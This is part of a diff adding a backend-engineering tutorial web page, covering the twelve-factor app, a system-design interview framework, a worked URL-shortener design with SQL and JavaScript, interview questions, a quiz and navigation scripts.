+        <tr><td>4</td><td>Backing services</td><td>DB, cache, queue are attached resources — swap by changing URL</td></tr>
+        <tr><td>5</td><td>Build, release, run</td><td>Strict separation of build and run stages (Docker)</td></tr>
+        <tr><td>6</td><td>Processes</td><td>Stateless processes — no sticky sessions, shared nothing</td></tr>
+        <tr><td>7</td><td>Port binding</td><td>App is self-contained, binds its own port</td></tr>
+        <tr><td>8</td><td>Concurrency</td><td>Scale via process model (more processes, not threads)</td></tr>
+        <tr><td>9</td><td>Disposability</td><td>Fast startup, graceful shutdown — can be killed anytime</td></tr>
+        <tr><td>10</td><td>Dev/prod parity</td><td>Keep dev, staging, prod as similar as possible</td></tr>
+        <tr><td>11</td><td>Logs</td><td>Treat logs as event streams — write to stdout, aggregate externally</td></tr>
+        <tr><td>12</td><td>Admin processes</td><td>Run admin tasks as one-off processes (migrations, scripts)</td></tr>
+      </tbody>
+    </table>
+
+  </div>
+
+  <div class="page-nav">
+    <button class="nav-btn" onclick="goTo(7)">← Caching & Queues</button>
+    <button class="nav-btn primary" onclick="goTo(9)">System Design →</button>
+  </div>
+</div>
+
+
+<!-- ══════════════════════════════════════════
+     PAGE 9 — SYSTEM DESIGN & INTERVIEWS
+══════════════════════════════════════════ -->
+<div class="page" id="page-9">
+  <div class="page-hero">
+    <div class="chapter-tag">Chapter 10</div>
+    <h1 class="page-title">System Design & Cracking Interviews</h1>
+    <p class="page-desc">This is where it all comes together. System design interviews test whether you can apply everything you've learned to build real systems at scale. Here's your battle plan.</p>
+    <div class="page-meta">
+      <span class="meta-chip">⏱ 40 min read</span>
+      <span class="meta-chip">🔴 Advanced</span>
+      <span class="meta-chip">🎯 Interview Focused</span>
+    </div>
+  </div>
+
+  <div class="content-body">
+
+    <h2>The System Design Interview Framework</h2>
+    <p>Never start designing immediately. Follow this structured approach every time:</p>
+
+    <div class="steps">
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-content">
+          <div class="step-title">Clarify Requirements (5 min)</div>
+          <div class="step-body">
+            Ask questions: Who are the users? What scale? Read-heavy or write-heavy? What's the latency requirement? What features are in scope?<br>
+            <em>"Before I start, I want to make sure I understand the requirements..."</em>
+          </div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">2</div>
+        <div class="step-content">
+          <div class="step-title">Estimate Scale (5 min)</div>
+          <div class="step-body">
+            DAU, reads/second, writes/second, storage needs. These numbers drive your design decisions.<br>
+            <em>"Let's say 10M DAU, 100:1 read:write ratio → ~1,000 reads/sec, ~10 writes/sec"</em>
+          </div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">3</div>
+        <div class="step-content">
+          <div class="step-title">High-Level Design (10 min)</div>
+          <div class="step-body">
+            Draw the main components: clients, API gateway, services, databases, caches. Don't go deep yet — get the skeleton right.
+          </div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">4</div>
+        <div class="step-content">
+          <div class="step-title">Deep Dive (15 min)</div>
+          <div class="step-body">
+            Pick the most interesting/critical components and go deep. Data model, API design, algorithms. Let the interviewer guide what to focus on.
+          </div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">5</div>
+        <div class="step-content">
+          <div class="step-title">Identify Bottlenecks & Trade-offs (5 min)</div>
+          <div class="step-body">
+            Where does this system fail? SPOF? What trade-offs did you make? How do you handle traffic spikes? Proactively mentioning trade-offs impresses interviewers.
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <h2>Worked Example: Design a URL Shortener (bit.ly)</h2>
+
+    <h3>Requirements</h3>
+    <ul>
+      <li><strong>Functional:</strong> Given a long URL, generate a short URL (e.g. bit.ly/abc123). Given a short URL, redirect to long URL.</li>
+      <li><strong>Non-functional:</strong> 100M URLs/day, 10:1 read:write ratio, URLs never deleted, < 100ms redirect latency.</li>
+    </ul>
+
+    <h3>Scale Estimation</h3>
+    <ul>
+      <li>Writes: 100M/day = ~1,160/second</li>
+      <li>Reads: 1B/day = ~11,600/second (heavily read-heavy)</li>
+      <li>Storage: 100M URLs × 500 bytes = 50GB/day. Over 5 years: ~90TB</li>
+    </ul>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">SQL</span>Schema design</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-sql">CREATE TABLE urls (
+  id          BIGINT PRIMARY KEY,       -- The numeric ID that becomes the short code
+  short_code  VARCHAR(8) UNIQUE NOT NULL, -- e.g. "abc1234"
+  long_url    TEXT NOT NULL,
+  user_id     BIGINT,                   -- Optional: who created it
+  expires_at  TIMESTAMPTZ,              -- Optional: expiry
+  clicks      BIGINT DEFAULT 0,         -- Counter (update async, not on every request)
+  created_at  TIMESTAMPTZ DEFAULT NOW()
+);
+
+CREATE INDEX idx_urls_short_code ON urls(short_code); -- Most queried field</code></pre>
+    </div>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Key algorithm — short code generation</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">// ── Approach 1: Base62 encoding of auto-increment ID ──
+// Simple, no collisions, but sequential (guessable)
+const CHARSET = '0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz';
+
+function encodeBase62(num) {
+  let result = '';
+  while (num > 0) {
+    result = CHARSET[num % 62] + result;
+    num = Math.floor(num / 62);
+  }
+  return result.padStart(7, '0'); // Ensure 7 characters
+}
+
+// ID 1 → "0000001", ID 3521614606208 → "aB3tYf9"
+// 7 chars of base62 = 62^7 = ~3.5 trillion URLs
+
+// ── Approach 2: Random short code with collision check ──
+function generateCode(length = 7) {
+  return Array.from({ length }, () => CHARSET[Math.floor(Math.random() * 62)]).join('');
+}
+
+async function createShortUrl(longUrl) {
+  let code;
+  let attempts = 0;
+  
+  do {
+    code = generateCode();
+    attempts++;
+    if (attempts > 10) throw new Error('Could not generate unique code');
+  } while (await db.query('SELECT 1 FROM urls WHERE short_code = $1', [code]).then(r => r.rows.length > 0));
+  
+  const result = await db.query(
+    'INSERT INTO urls (short_code, long_url) VALUES ($1, $2) RETURNING *',
+    [code, longUrl]
+  );
+  
+  return result.rows[0];
+}
+
+// ── Redirect endpoint ── (the HOT PATH — cache everything)
+app.get('/:code', async (req, res) => {
+  const { code } = req.params;
+  
+  // 1. Check Redis cache first (most requests hit cache)
+  let longUrl = await redis.get(`url:${code}`);
+  
+  if (!longUrl) {
+    // 2. Cache miss — hit DB
+    const result = await db.query('SELECT long_url FROM urls WHERE short_code = $1', [code]);
+    
+    if (!result.rows.length) {
+      return res.status(404).send('URL not found');
+    }
+    
+    longUrl = result.rows[0].long_url;
+    
+    // 3. Cache for 24 hours (URLs rarely change)
+    await redis.setEx(`url:${code}`, 86400, longUrl);
+  }
+  
+  // 4. Track click asynchronously (don't slow down redirect)
+  clickQueue.add('track', { code, timestamp: Date.now(), userAgent: req.headers['user-agent'] });
+  
+  // 5. Redirect
+  res.redirect(301, longUrl); // 301 = permanent (browsers cache it too!)
+});</code></pre>
+    </div>
+
+    <h2>Key System Design Concepts — Quick Reference</h2>
+
+    <table>
+      <thead>
+        <tr><th>Concept</th><th>When to apply it</th><th>Trade-off</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><strong>Read Replicas</strong></td>
+          <td>Read-heavy workloads (>70% reads)</td>
+          <td>Eventual consistency on reads, more DB infra</td>
+        </tr>
+        <tr>
+          <td><strong>Caching (Redis)</strong></td>
+          <td>Expensive/frequent reads, rate limiting</td>
+          <td>Stale data risk, cache invalidation complexity</td>
+        </tr>
+        <tr>
+          <td><strong>CDN</strong></td>
+          <td>Static assets, global audience</td>
+          <td>Cache invalidation, cost</td>
+        </tr>
+        <tr>
+          <td><strong>Message Queue</strong></td>
+          <td>Async tasks, microservice communication</td>
+          <td>Added latency, eventual consistency</td>
+        </tr>
+        <tr>
+          <td><strong>Sharding</strong></td>
+          <td>Single DB can't handle write load</td>
+          <td>Complex cross-shard queries, resharding pain</td>
+        </tr>
+        <tr>
+          <td><strong>Load Balancer</strong></td>
+          <td>Single server at capacity, HA needed</td>
+          <td>Requires stateless servers, shared session store</td>
+        </tr>
+        <tr>
+          <td><strong>API Gateway</strong></td>
+          <td>Microservices with shared cross-cutting concerns</td>
+          <td>SPOF if not HA, added latency hop</td>
+        </tr>
+        <tr>
+          <td><strong>CQRS</strong></td>
+          <td>Read and write models have very different shapes</td>
+          <td>Complexity, eventual consistency</td>
+        </tr>
+      </tbody>
+    </table>
+
+    <h2>Common Backend Interview Questions</h2>
+
+    <h3>Conceptual Questions</h3>
+    <ul>
+      <li>"Explain how a JWT works and its security implications"</li>
+      <li>"What's the difference between authentication and authorization?"</li>
+      <li>"How do you prevent SQL injection?"</li>
+      <li>"What is an index and when would you not create one?"</li>
+      <li>"Explain the N+1 query problem and how to solve it"</li>
+      <li>"What's the difference between REST and GraphQL? When use each?"</li>
+      <li>"How does HTTPS work?"</li>
+      <li>"What are ACID properties?"</li>
+      <li>"Explain eventual consistency vs strong consistency"</li>
+      <li>"What's the CAP theorem?"</li>
+    </ul>
+
+    <h3>System Design Questions</h3>
+    <ul>
+      <li>"Design a URL shortener (bit.ly)"</li>
+      <li>"Design a rate limiter"</li>
+      <li>"Design Twitter's feed (timeline)"</li>
+      <li>"Design a file upload system"</li>
+      <li>"Design a notification system"</li>
+      <li>"Design a real-time chat application"</li>
+      <li>"How would you scale a SQL database?"</li>
+      <li>"Design Netflix's recommendation system (at high level)"</li>
+    </ul>
+
+    <h3>Coding Questions (Backend Focus)</h3>
+    <ul>
+      <li>Implement a middleware function (logging, rate limiting, auth)</li>
+      <li>Write SQL queries: JOINs, aggregations, CTEs</li>
+      <li>Implement a basic LRU cache</li>
+      <li>Design and implement a REST API endpoint</li>
+      <li>Debug a slow query (given EXPLAIN ANALYZE output)</li>
+    </ul>
+
+    <h2>The Mental Model That Unlocks Everything</h2>
+
+    <div class="callout tip">
+      <div class="callout-title">🧠 The Core Insight</div>
+      <p>Every backend problem is fundamentally about three things:</p>
+      <ol style="margin-top:8px">
+        <li><strong>Where does the data live?</strong> (Database choice, schema design, indexing)</li>
+        <li><strong>How does it move?</strong> (APIs, queues, events, caching)</li>
+        <li><strong>Who can access it?</strong> (Auth, permissions, security)</li>
+      </ol>
+      <p style="margin-top:10px">When you get a system design question, map every requirement to one of these three. The rest is trade-offs between complexity, scale, and consistency.</p>
+    </div>
+
+    <div class="interview-tip">
+      <div class="interview-label">🎯 Final Interview Advice</div>
+      <p><strong>Think out loud.</strong> Interviewers want to hear your reasoning, not just your answer. Say "I'm considering X vs Y because..." and explain trade-offs. <strong>Ask clarifying questions</strong> before diving in. <strong>Start simple</strong>, then add complexity when prompted. <strong>Know your fundamentals cold</strong> — HTTP methods, SQL JOINs, auth flow, ACID — these come up in every interview. <strong>Build real projects</strong> — nothing teaches backend like fighting a real database under load or debugging a race condition at 2am.</p>
+    </div>
+
+    <div class="quiz">
+      <div class="quiz-title">🧠 Final Boss Quiz</div>
+      <div class="quiz-q">You're building Twitter's timeline. 100M users, each following ~500 accounts, ~10,000 tweets/second. Reading a timeline should be < 50ms. What's the best approach?</div>
+      <div class="quiz-options">
+        <div class="quiz-opt" onclick="quiz(this, false)"><span>A</span> On read: JOIN tweets table WHERE user_id IN (following_list) ORDER BY created_at LIMIT 20</div>
+        <div class="quiz-opt" onclick="quiz(this, true)"><span>B</span> Fan-out on write: when a tweet is posted, push it into each follower's pre-computed timeline cache in Redis</div>
+        <div class="quiz-opt" onclick="quiz(this, false)"><span>C</span> Store all tweets in one table and add a composite index on (user_id, created_at)</div>
+        <div class="quiz-opt" onclick="quiz(this, false)"><span>D</span> Use GraphQL — it fetches only what you need</div>
+      </div>
+      <div class="quiz-feedback" id="qf2">
+        ✅ Fan-out on write! When a user tweets, you push to all follower timelines immediately. Reads are instant (just fetch your pre-built list from Redis). Trade-off: celebrities with 50M followers = expensive fan-out. Twitter actually uses a hybrid: fan-out on write for most users, fan-out on read for celebrities (merge at read time).
+      </div>
+    </div>
+
+    <div style="text-align:center; padding: 40px 0 20px; border-top: 1px solid var(--border); margin-top:40px">
+      <div style="font-family: 'Playfair Display', serif; font-size:28px; color:var(--accent); margin-bottom:12px">🎉 You've Completed Backend Mastery</div>
+      <p style="color:var(--text-dim); max-width:480px; margin:0 auto">You now have the mental model to tackle any backend problem. The next step: build something. A real project, with a real database, handling real edge cases. That's where the knowledge becomes intuition.</p>
+      <div style="margin-top:20px; display:flex; gap:12px; justify-content:center; flex-wrap:wrap">
+        <div class="meta-chip">✅ HTTP & REST</div>
+        <div class="meta-chip">✅ SQL & NoSQL</div>
+        <div class="meta-chip">✅ Auth & Security</div>
+        <div class="meta-chip">✅ Caching & Queues</div>
+        <div class="meta-chip">✅ Scaling & Architecture</div>
+        <div class="meta-chip">✅ System Design</div>
+      </div>
+    </div>
+
+  </div>
+
+  <div class="page-nav">
+    <button class="nav-btn" onclick="goTo(8)">← Scaling & Architecture</button>
+    <button class="nav-btn" onclick="goTo(0)">Start Over →</button>
+  </div>
+</div>
+
+</main>
+
+<script>
+  hljs.highlightAll();
+
+  const TOTAL = 10;
+  let visited = new Set([0]);
+  let current = 0;
+
+  function goTo(idx) {
+    // Hide current
+    document.getElementById(`page-${current}`).classList.remove('active');
+    document.querySelectorAll('.nav-item')[current].classList.remove('active');
+
+    // Mark visited
+    visited.add(idx);
+    document.querySelectorAll('.nav-item')[current].classList.add('done');
+
+    // Show new
+    current = idx;
+    document.getElementById(`page-${current}`).classList.add('active');
+    document.querySelectorAll('.nav-item')[current].classList.remove('done');
+    document.querySelectorAll('.nav-item')[current].classList.add('active');
+
+    // Scroll to top
+    document.getElementById('main').scrollTo({ top: 0, behavior: 'smooth' });
+
+    updateProgress();
+  }
+
+  function updateProgress() {
+    const count = visited.size;
+    document.getElementById('progress-text').textContent = `${count} / ${TOTAL}`;
+    document.getElementById('progress-fill').style.width = `${(count / TOTAL) * 100}%`;
+  }
+
+  function quiz(el, correct) {
+    const container = el.closest('.quiz');
+    const opts = container.querySelectorAll('.quiz-opt');
+    const feedback = container.querySelector('.quiz-feedback');
+
+    opts.forEach(o => {
+      o.onclick = null;
+      o.style.cursor = 'default';
+    });
+
+    if (correct) {
+      el.classList.add('correct');
+      feedback.classList.add('show', 'correct');
+    } else {
+      el.classList.add('wrong');
+      feedback.classList.add('show', 'wrong');
+      feedback.textContent = '❌ Not quite. Think about latency — a JOIN across millions of rows on every read would be far too slow. Pre-compute the answer!';
+    }
+  }
+
+  function copyCode(btn) {
+    const pre = btn.closest('.code-wrap').querySelector('pre');
+    navigator.clipboard.writeText(pre.textContent.trim()).then(() => {
+      btn.textContent = 'Copied!';
+      setTimeout(() => btn.textContent = 'Copy', 2000);
+    });
+  }
+
+  updateProgress();
+</script>
+</body>
+</html>
